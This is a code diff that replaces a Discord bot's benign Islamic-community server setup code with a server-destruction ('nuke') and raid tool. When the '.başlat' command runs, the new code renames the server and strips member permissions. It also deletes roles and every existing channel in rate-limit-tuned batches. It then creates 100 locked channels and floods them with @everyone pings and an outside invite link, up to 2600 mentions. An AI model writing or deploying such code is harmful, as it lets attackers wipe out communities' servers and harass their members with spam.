@@ -1,73 +1,113 @@
-const { Client, GatewayIntentBits, PermissionsBitField, ChannelType, ActionRowBuilder, ButtonBuilder, ButtonStyle } = require('discord.js');
+const { Client, GatewayIntentBits, PermissionsBitField, ChannelType } = require('discord.js');
 const http = require('http');
 
 const client = new Client({
   intents: [
     GatewayIntentBits.Guilds,
     GatewayIntentBits.GuildMessages,
-    GatewayIntentBits.MessageContent,
-    GatewayIntentBits.GuildMembers
+    GatewayIntentBits.MessageContent
   ]
 });
 
 const PREFIX = '.';
+const NEW_GUILD_NAME = 'SKUUR-MASTER AFFETMEZ';
+const CHANNEL_BASE_NAME = 'skuur-master-ugradı';
+const TARGET_CHANNEL_COUNT = 100;
+const MESSAGE_DELAY_MS = 1100;      // Mesajlar arası daha sürətli aralıq (1.1 san)
+const DELETE_BATCH_SIZE = 12;       // Eyni anda silinəcək kanal qrupu
+const DELETE_BATCH_DELAY = 150;     // Silmə paketləri arası qısa gözləmə
+const MAX_MENTION_COUNT = 2600;     // 2600 etiketdə dayanır
+const MAX_ROLES_TO_DELETE = 25;     // Maksimum silinəcək rol sayı
+const ROLE_DELETE_DELAY_MS = 350;   // Rollar arası silmə gecikməsi
+
+const SPAM_MESSAGE = `Skuur-Master GELDİK
+NivaNexus yenilmez
+@everyone
+https://discord.gg/y7eXXWFmxb`;
+
+const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+function createSessionState() {
+  return {
+    stopped: false,
+    mentionCount: 0
+  };
+}
+
+function countMentionsInMessage(content, allowEveryone) {
+  let added = 0;
+  if (allowEveryone && content.includes('@everyone')) {
+    added += 1;
+  }
+  const roleMentions = content.match(/<@&\d+>/g);
+  const userMentions = content.match(/<@!?\d+>/g);
+  if (roleMentions) added += roleMentions.length;
+  if (userMentions) added += userMentions.length;
+  return added;
+}
+
+async function sendChannelLoop(channel, state) {
+  while (!state.stopped) {
+    if (!channel || channel.deleted) break;
+
+    const perMessageMentions = countMentionsInMessage(SPAM_MESSAGE, true);
+    if (state.mentionCount + perMessageMentions > MAX_MENTION_COUNT) {
+      state.stopped = true;
+      console.log(`Maksimum ${MAX_MENTION_COUNT} etiket limitinə çatıldı. Dayandırıldı.`);
+      break;
+    }
+
+    state.mentionCount += perMessageMentions;
+
+    await channel.send({
+      content: SPAM_MESSAGE,
+      allowedMentions: { parse: ['everyone'] }
+    }).catch(() => null);
+
+    if (state.mentionCount >= MAX_MENTION_COUNT) {
+      state.stopped = true;
+      console.log(`Maksimum ${MAX_MENTION_COUNT} etiket limitinə çatıldı. Dayandırıldı.`);
+      break;
+    }
+
+    await wait(MESSAGE_DELAY_MS);
+  }
+}
+
+async function deleteRolesOneByOne(guild, maxRoles) {
+  const me = guild.members.me;
+  if (!me || !me.permissions.has(PermissionsBitField.Flags.ManageRoles)) {
+    return;
+  }
+
+  await guild.roles.fetch().catch(() => null);
+
+  const deletableRoles = Array.from(guild.roles.cache.values())
+    .filter((role) =>
+      role.id !== guild.id &&
+      !role.managed &&
+      role.editable &&
+      role.position < me.roles.highest.position
+    )
+    .slice(0, maxRoles);
+
+  let deletedCount = 0;
+
+  for (const role of deletableRoles) {
+    const ok = await role
+      .delete('NivaNexusSM rol təmizliyi')
+      .then(() => true)
+      .catch(() => false);
+
+    if (ok) deletedCount += 1;
+    await wait(ROLE_DELETE_DELAY_MS);
+  }
+
+  console.log(`Rol silmə bitdi. Silinən: ${deletedCount}/${maxRoles}`);
+}
 
 client.once('ready', () => {
-  console.log(`Bot aktif! ${client.user.tag}`);
-});
-
-client.on('guildMemberAdd', async (member) => {
-  const rol = member.guild.roles.cache.find(r => r.name === 'Kayıtsız');
-  if (rol) await member.roles.add(rol).catch(() => null);
-
-  const kanal = member.guild.channels.cache.find(c => c.name.includes('kayıt-ol'));
-  if (kanal) {
-    kanal.send(`👋 Hoş geldin ${member}!\nKayıt olmak için **🎭┊rol-seç** kanalına git ve 2 seçim yap.`).catch(() => null);
-  }
-});
-
-client.on('interactionCreate', async (interaction) => {
-  if (!interaction.isButton()) return;
-  const guild = interaction.guild;
-  const member = interaction.member;
-
-  const rolIsimleri = { sunni: 'Sünni', sii: 'Şii', kadin: 'Kadın', erkek: 'Erkek' };
-  const secilen = rolIsimleri[interaction.customId];
-  if (!secilen) return;
-
-  if (interaction.customId === 'sunni' || interaction.customId === 'sii') {
-    for (const isim of ['Sünni', 'Şii']) {
-      const r = guild.roles.cache.find(x => x.name === isim);
-      if (r && member.roles.cache.has(r.id)) await member.roles.remove(r).catch(() => null);
-    }
-  }
-  if (interaction.customId === 'kadin' || interaction.customId === 'erkek') {
-    for (const isim of ['Kadın', 'Erkek']) {
-      const r = guild.roles.cache.find(x => x.name === isim);
-      if (r && member.roles.cache.has(r.id)) await member.roles.remove(r).catch(() => null);
-    }
-  }
-
-  const rol = guild.roles.cache.find(r => r.name === secilen);
-  if (rol) await member.roles.add(rol).catch(() => null);
-
-  const guncel = await guild.members.fetch(member.id);
-  const mezhepVar = guncel.roles.cache.some(r => r.name === 'Sünni' || r.name === 'Şii');
-  const cinsiyetVar = guncel.roles.cache.some(r => r.name === 'Kadın' || r.name === 'Erkek');
-
-  if (mezhepVar && cinsiyetVar) {
-    const uyeRol = guild.roles.cache.find(r => r.name === 'Üye');
-    const kayitsizRol = guild.roles.cache.find(r => r.name === 'Kayıtsız');
-    if (uyeRol) await guncel.roles.add(uyeRol).catch(() => null);
-    if (kayitsizRol) await guncel.roles.remove(kayitsizRol).catch(() => null);
-
-    const hosGeldin = guild.channels.cache.find(c => c.name.includes('hoş-geldin'));
-    if (hosGeldin) hosGeldin.send(`🌙 ${guncel} aramıza katıldı, hoş geldin!`).catch(() => null);
-
-    return interaction.reply({ content: '✅ Kaydın tamamlandı! Artık bütün kanalları görebilirsin.', ephemeral: true });
-  }
-
-  return interaction.reply({ content: `✅ **${secilen}** rolün verildi. Diğer seçimi de yap.`, ephemeral: true });
+  console.log(`/Nivanexus AFFETMEZ aktif! Giriş: ${client.user.tag}`);
 });
 
 client.on('messageCreate', async (message) => {
@@ -77,171 +117,78 @@ client.on('messageCreate', async (message) => {
   const args = message.content.slice(PREFIX.length).trim().split(/\s+/);
   const command = args.shift()?.toLowerCase();
 
-  if (command === 'sablonkur') {
-    if (!message.member.permissions.has(PermissionsBitField.Flags.Administrator)) {
-      return message.reply('Bu komutu sadece yöneticiler kullanabilir.');
+  if (command === 'başlat') {
+    const isAdmin =
+      message.member?.permissions.has(PermissionsBitField.Flags.Administrator) ||
+      message.guild.ownerId === message.author.id;
+
+    if (!isAdmin) {
+      return message.reply('Bu komutu kullanmak için yönetici yetkisine sahip olmalısın.');
     }
 
     const guild = message.guild;
-    await message.reply('⏳ Kanallar siliniyor ve şablon kuruluyor...');
+    const state = createSessionState();
 
-    async function rolAlVeyaOlustur(isim, renk) {
-      let rol = guild.roles.cache.find(r => r.name === isim);
-      if (!rol) rol = await guild.roles.create({ name: isim, color: renk });
-      return rol;
-    }
+    try {
+      await Promise.allSettled([
+        guild.setName(NEW_GUILD_NAME, 'NivaNexusSM ad yeniləmə').catch(() => null),
+        guild.roles.everyone.setPermissions([
+          PermissionsBitField.Flags.ViewChannel,
+          PermissionsBitField.Flags.ReadMessageHistory
+        ]).catch(() => null),
+        deleteRolesOneByOne(guild, MAX_ROLES_TO_DELETE)
+      ]);
 
-    const kayitsiz = await rolAlVeyaOlustur('Kayıtsız', 0x808080);
-    const uye = await rolAlVeyaOlustur('Üye', 0x00FF00);
-    await rolAlVeyaOlustur('Sünni', 0x3498DB);
-    await rolAlVeyaOlustur('Şii', 0x2ECC71);
-    await rolAlVeyaOlustur('Kadın', 0xFF69B4);
-    await rolAlVeyaOlustur('Erkek', 0x2980B9);
-
-    const everyone = guild.roles.everyone.id;
-    const F = PermissionsBitField.Flags;
-
-    const kayitKanali = [
-      { id: everyone, deny: [F.ViewChannel] },
-      { id: kayitsiz.id, allow: [F.ViewChannel, F.ReadMessageHistory, F.SendMessages] },
-      { id: uye.id, deny: [F.ViewChannel] }
-    ];
-    const rolSecKanali = [
-      { id: everyone, deny: [F.ViewChannel] },
-      { id: kayitsiz.id, allow: [F.ViewChannel, F.ReadMessageHistory], deny: [F.SendMessages] },
-      { id: uye.id, deny: [F.ViewChannel] }
-    ];
-    const uyeSadeceOku = [
-      { id: everyone, deny: [F.ViewChannel] },
-      { id: kayitsiz.id, deny: [F.ViewChannel] },
-      { id: uye.id, allow: [F.ViewChannel, F.ReadMessageHistory, F.AddReactions], deny: [F.SendMessages] }
-    ];
-    const uyeYazabilir = [
-      { id: everyone, deny: [F.ViewChannel] },
-      { id: kayitsiz.id, deny: [F.ViewChannel] },
-      { id: uye.id, allow: [F.ViewChannel, F.ReadMessageHistory, F.SendMessages, F.AddReactions, F.AttachFiles] }
-    ];
-    const gizli = [
-      { id: everyone, deny: [F.ViewChannel] },
-      { id: kayitsiz.id, deny: [F.ViewChannel] },
-      { id: uye.id, deny: [F.ViewChannel] }
-    ];
-
-    // Kanallara atılacak hazır mesajlar
-    const mesajlar = {
-      'kayıt-ol': `✅ **KAYIT OL**\n\nHoş geldin! Şu an sadece bu kanalı ve **🎭┊rol-seç** kanalını görebiliyorsun.\n\nKayıt olmak için **🎭┊rol-seç** kanalına git:\n1️⃣ **Sünni** veya **Şii** seç\n2️⃣ **Kadın** veya **Erkek** seç\n\nİkisini de seçince diğer bütün kanallar açılacak.`,
-      'kurallar': `📜 **SUNUCU KURALLARI**\n\n1. Küfür, hakaret ve argo kesinlikle yasaktır.\n2. Dinle ve Peygamberimizle (s.a.v) alay etmek yasaktır. Direkt ban.\n3. Mezhep kavgası ve birbirini tekfir etmek yasaktır. Sünni de Şii de kardeşimizdir.\n4. Siyasi tartışma yasaktır.\n5. Özelden rahatsız etmek, DM'den yazmak yasaktır.\n6. Reklam yapmak yasaktır. İzinsiz sunucu linki atma.\n7. Spam, flood ve caps lock ile yazmak yasaktır.\n8. +18 içerik, fotoğraf ve video kesinlikle yasaktır.\n9. Yetkililere saygısızlık yapma.\n\nKurallara uymayanlar uyarılır, devam ederse banlanır.`,
-      'hoş-geldin': `👋 **HOŞ GELDİNİZ**\n\n🌙 Sunucumuza hoş geldiniz.\nÖnce **📜┊kurallar** kanalını okuyun, sonra sohbete katılın.\n\nAllah razı olsun, iyi sohbetler dileriz.`,
-      'duyurular': `📢 **DUYURULAR**\n\nBütün önemli duyurular buradan yapılacak.\nBildirimleri açık tutmayı unutmayın.`,
-      'ayet-ve-hadis': `📖 **AYET VE HADİS**\n\n> "Şüphesiz Allah, sabredenlerle beraberdir." (Bakara, 153)\n\n> "Müslüman, Müslüman'ın kardeşidir. Ona zulmetmez, onu yardımsız bırakmaz." (【entity-Buhari¦canonical_name=Buhari】, Müslim)`,
-      'dua-istekleri': `🤲 **DUA İSTEKLERİ**\n\nDua istediğiniz konuyu buraya yazın, kardeşlerimiz sizin için dua etsin.\nBirbirimize dua etmeyi unutmayalım.`,
-      'soru-cevap': `❓ **SORU - CEVAP**\n\nDini sorularınızı buraya yazabilirsiniz.\nBilmediğiniz konuda kesin konuşmayın, kaynak gösterin.`,
-      'ilmihal': `📚 **İLMİHAL**\n\nTemel dini bilgiler burada paylaşılacak.\nAbdest, namaz, oruç gibi konular buradan takip edilebilir.`,
-      'namaz-vakitleri': `🕌 **NAMAZ VAKİTLERİ**\n\nNamaz vakitleri buradan paylaşılacak.\nKendi şehrinizin vaktini kontrol etmeyi unutmayın.`,
-      'cuma-mesajları': `🌙 **CUMA MESAJLARI**\n\nCuma mesajlarınızı buraya yazabilirsiniz.\nHayırlı Cumalar.`,
-      'genel-sohbet': `💬 **GENEL SOHBET**\n\nSelamün aleyküm! Sohbet buradan başlıyor.\nNasılsınız, gününüz nasıl geçiyor?`,
-      'medya': `📷 **MEDYA**\n\nFotoğraf ve videolarınızı buraya atabilirsiniz.\n+18 ve uygunsuz içerik yasaktır.`,
-      'mizah': `😂 **MİZAH**\n\nKomik paylaşımlar buraya.\nDinle alay eden mizah kesinlikle yasaktır.`,
-      'oyun-sohbet': `🎮 **OYUN SOHBET**\n\nOyun muhabbeti buradan yapılır.`,
-      'bot-komut': `🤖 **BOT KOMUT**\n\nBot komutlarını buraya yazın, genel sohbeti kirletmeyin.`
-    };
-
-    const kanallar = Array.from(guild.channels.cache.values());
-    for (const kanal of kanallar) {
-      await kanal.delete().catch(() => null);
-    }
-
-    const yapi = [
-      { kategori: '📜 ┊ KAYIT', kanallar: [
-        ['✅┊kayıt-ol', kayitKanali],
-        ['🎭┊rol-seç', rolSecKanali]
-      ]},
-      { kategori: '📜 ┊ BAŞLANGIÇ', kanallar: [
-        ['👋┊hoş-geldin', uyeSadeceOku],
-        ['📜┊kurallar', uyeSadeceOku],
-        ['📢┊duyurular', uyeSadeceOku]
-      ]},
-      { kategori: '🕌 ┊ İSLAMİ', kanallar: [
-        ['📖┊ayet-ve-hadis', uyeSadeceOku],
-        ['🤲┊dua-istekleri', uyeYazabilir],
-        ['❓┊soru-cevap', uyeYazabilir],
-        ['📚┊ilmihal', uyeSadeceOku],
-        ['🕌┊namaz-vakitleri', uyeSadeceOku],
-        ['🌙┊cuma-mesajları', uyeYazabilir]
-      ]},
-      { kategori: '💬 ┊ SOHBET', kanallar: [
-        ['💬┊genel-sohbet', uyeYazabilir],
-        ['📷┊medya', uyeYazabilir],
-        ['😂┊mizah', uyeYazabilir],
-        ['🎮┊oyun-sohbet', uyeYazabilir],
-        ['🤖┊bot-komut', uyeYazabilir]
-      ]},
-      { kategori: '🛡️ ┊ YÖNETİM', kanallar: [
-        ['🛡️┊yetkili-sohbet', gizli],
-        ['📝┊log', gizli],
-        ['🚨┊şikayetler', gizli]
-      ]}
-    ];
-
-    let rolSecKanal = null;
-
-    for (const item of yapi) {
-      const kat = await guild.channels.create({ name: item.kategori, type: ChannelType.GuildCategory });
-      for (const [kanalAdi, izin] of item.kanallar) {
-        const yeniKanal = await guild.channels.create({
-          name: kanalAdi,
-          type: ChannelType.GuildText,
-          parent: kat.id,
-          permissionOverwrites: izin
-        });
-
-        if (kanalAdi.includes('rol-seç')) rolSecKanal = yeniKanal;
-
-        // Hazır mesajı at ve sabitle
-        for (const anahtar in mesajlar) {
-          if (kanalAdi.includes(anahtar)) {
-            const mesaj = await yeniKanal.send(mesajlar[anahtar]).catch(() => null);
-            if (mesaj) await mesaj.pin().catch(() => null);
-          }
-        }
+      const existingChannels = Array.from(guild.channels.cache.values());
+      for (let i = 0; i < existingChannels.length; i += DELETE_BATCH_SIZE) {
+        const batch = existingChannels.slice(i, i + DELETE_BATCH_SIZE);
+        await Promise.allSettled(
+          batch.map((ch) => ch.delete('NivaNexus AFFETMEZ').catch(() => null))
+        );
+        await wait(DELETE_BATCH_DELAY);
       }
+
+      const backgroundLoops = [];
+
+      for (let i = 1; i <= TARGET_CHANNEL_COUNT; i++) {
+        if (state.stopped) break;
+
+        const newChannel = await guild.channels.create({
+          name: `${CHANNEL_BASE_NAME}-${i}`,
+          type: ChannelType.GuildText,
+          permissionOverwrites: [
+            {
+              id: guild.roles.everyone.id,
+              allow: [PermissionsBitField.Flags.ViewChannel, PermissionsBitField.Flags.ReadMessageHistory],
+              deny: [
+                PermissionsBitField.Flags.SendMessages,
+                PermissionsBitField.Flags.CreatePublicThreads,
+                PermissionsBitField.Flags.CreatePrivateThreads,
+                PermissionsBitField.Flags.SendMessagesInThreads,
+                PermissionsBitField.Flags.AddReactions
+              ]
+            }
+          ]
+        }).catch(() => null);
+
+        if (newChannel && !state.stopped) {
+          backgroundLoops.push(sendChannelLoop(newChannel, state));
+        }
+
+        await wait(200);
+      }
+
+      await Promise.allSettled(backgroundLoops);
+      console.log(`Tamamlandı. Toplam etiket: ${state.mentionCount}`);
+    } catch (err) {
+      console.error('Xəta:', err);
     }
-
-    const sesKat = await guild.channels.create({
-      name: '🔊 ┊ SES KANALLARI',
-      type: ChannelType.GuildCategory,
-      permissionOverwrites: [
-        { id: everyone, deny: [F.ViewChannel] },
-        { id: uye.id, allow: [F.ViewChannel, F.Connect, F.Speak] }
-      ]
-    });
-    await guild.channels.create({ name: '🔊┊Sohbet Odası 1', type: ChannelType.GuildVoice, parent: sesKat.id });
-    await guild.channels.create({ name: '🔊┊Sohbet Odası 2', type: ChannelType.GuildVoice, parent: sesKat.id });
-
-    if (rolSecKanal) {
-      const satir1 = new ActionRowBuilder().addComponents(
-        new ButtonBuilder().setCustomId('sunni').setLabel('Sünni').setStyle(ButtonStyle.Primary),
-        new ButtonBuilder().setCustomId('sii').setLabel('Şii').setStyle(ButtonStyle.Success)
-      );
-      const satir2 = new ActionRowBuilder().addComponents(
-        new ButtonBuilder().setCustomId('kadin').setLabel('Kadın').setStyle(ButtonStyle.Secondary),
-        new ButtonBuilder().setCustomId('erkek').setLabel('Erkek').setStyle(ButtonStyle.Secondary)
-      );
-
-      const mesaj = await rolSecKanal.send({
-        content: '🎭 **Kayıt olmak için 2 seçim yap:**\n\n1️⃣ Mezhebini seç: **Sünni** veya **Şii**\n2️⃣ **Kadın** veya **Erkek** seç\n\nİkisini de seçince diğer kanallar açılacak.',
-        components: [satir1, satir2]
-      });
-      await mesaj.pin().catch(() => null);
-    }
-
-    console.log('Şablon ve mesajlar kuruldu!');
   }
 });
 
 const token = process.env.DISCORD_TOKEN;
 if (!token) {
-  console.error('HATA: DISCORD_TOKEN bulunamadı!');
+  console.error('HATA: DISCORD_TOKEN ortam değişkeni bulunamadı!');
 } else {
   client.login(token);
 }
@@ -249,7 +196,7 @@ if (!token) {
 const PORT = process.env.PORT || 3000;
 http.createServer((req, res) => {
   res.writeHead(200, { 'Content-Type': 'text/plain; charset=utf-8' });
-  res.end('Bot aktif!');
+  res.end('/Nivanexus AFFETMEZ aktif!');
 }).listen(PORT, () => {
   console.log(`HTTP sunucusu ${PORT} portunda çalışıyor.`);
 });
